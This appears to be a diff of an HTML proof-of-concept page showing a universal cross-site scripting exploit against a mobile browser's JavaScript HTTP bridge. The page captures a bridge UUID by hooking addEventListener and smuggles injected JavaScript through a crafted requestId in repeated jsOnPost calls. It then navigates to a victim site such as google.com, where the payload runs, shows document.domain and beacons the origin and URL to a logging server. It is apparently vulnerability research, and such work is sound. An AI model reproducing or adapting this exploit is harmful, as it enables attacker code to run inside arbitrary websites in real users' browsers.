@@ -1,8 +1,71 @@
 <!DOCTYPE html>
-<html><head><meta charset="utf-8"><title>ATTACKER PANEL</title></head>
-<body style="font-family:sans-serif;background:#ffd;padding:12px;border:6px solid #a60">
-<h2>ATTACKER-CONTROLLED PANEL</h2>
-<p>Origin: <span id="org"></span> — opened by a webpage via
-<code>sbrowser://seznam.page.link/browser/…</code> with zero gesture.</p>
-<script>document.getElementById('org').textContent = location.origin;</script>
-</body></html>
+<html>
+<head><meta charset="utf-8"><title>F20R</title></head>
+<body style="font:14px monospace;padding:12px">
+<h3>F20 reliable verification (origin-guarded payload)</h3>
+<div id="s">starting…</div>
+<script>
+(function () {
+  var orig = window.addEventListener.bind(window);
+  window.addEventListener = function (type, fn, opts) {
+    try {
+      if (typeof type === "string" && /^[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}$/.test(type)) {
+        window.__UUID = type;
+        document.getElementById("s").textContent = "uuid=" + type;
+        b("uuid-captured " + type);
+      }
+    } catch (e) {}
+    return orig(type, fn, opts);
+  };
+})();
+function b(m) { try { new Image().src = "http://localhost:8043/log?m=" + encodeURIComponent(m); } catch (e) {} }
+
+// ORIGIN-GUARDED PROOF PAYLOAD:
+//  - lands on the ATTACKER page (early shot, pre-navigation): SILENT no-op (never blocks
+//    the navigation timer with an alert — this was the bug that froze earlier attempts)
+//  - lands on ANY other document (the victim, e.g. https://www.google.com/):
+//    alert(document.domain) + title + banner + beacon
+var P = "(function(){var o=location.origin;if(o==='http://localhost:8000'||o==='http://127.0.0.1:8000'){document.title='early-hit-ignored';return 0}" +
+  "alert('F20 UXSS VERIFIED — attacker JavaScript is executing in this document. document.domain = '+document.domain+' / origin = '+location.origin);" +
+  "document.title='F20PWNED-'+document.domain;" +
+  "var d=document.createElement('div');d.style.cssText='position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#0a0;color:#fff;font:16px monospace;padding:12px';" +
+  "d.textContent='F20 UXSS VERIFIED: document.domain='+document.domain+' origin='+location.origin;document.body.appendChild(d);" +
+  "var i=new Image();i.src='http://localhost:8043/log?m='+encodeURIComponent('F20PWNED-alert@'+location.origin+' domain='+document.domain+' href='+location.href);return 1})()";
+
+var RID = (new URLSearchParams(location.search).get("rid") === "plain")
+  ? "verify-plain-control"
+  : '"}},x:(' + P + '),q:{z:{requestId:"';
+
+var q = new URLSearchParams(location.search);
+var D = parseInt(q.get("d") || "250", 10);
+var W = parseInt(q.get("w") || "80", 10);
+var N = parseInt(q.get("n") || "16", 10);
+var STEP = parseInt(q.get("step") || "35", 10);
+var T = q.get("target") || "https://www.google.com/";
+
+function go() {
+  var uuid = window.__UUID;
+  if (!uuid) { b("FAIL no-uuid"); document.getElementById("s").textContent = "NO UUID"; return; }
+  b("firing N=" + N + " shots d=" + D + " step=" + STEP + " target=" + T);
+  for (var i = 0; i < N; i++) {
+    var dd = D + i * STEP;
+    var msg = {
+      token: uuid,
+      requestId: RID,
+      content: {
+        url: "http://localhost:8043/delay?d=" + dd,
+        method: "POST",
+        headers: { "Content-Type": "text/plain" },
+        data: "v24-" + i
+      }
+    };
+    try { window.sbrowserHttpBridge.jsOnPost(JSON.stringify(msg)); } catch (e) { b("FAIL jsOnPost " + e); }
+  }
+  document.getElementById("s").textContent = "posted " + N + " shots, navigating in " + W + "ms";
+  setTimeout(function () { var hop="http://localhost:8043/redir?d=600&to="+encodeURIComponent(T); b("navigating via hop -> "+T); location.href = hop; }, W);
+}
+setTimeout(function () { go(); }, 700);
+b("attacker loaded " + location.href);
+</script>
+</body>
+</html>
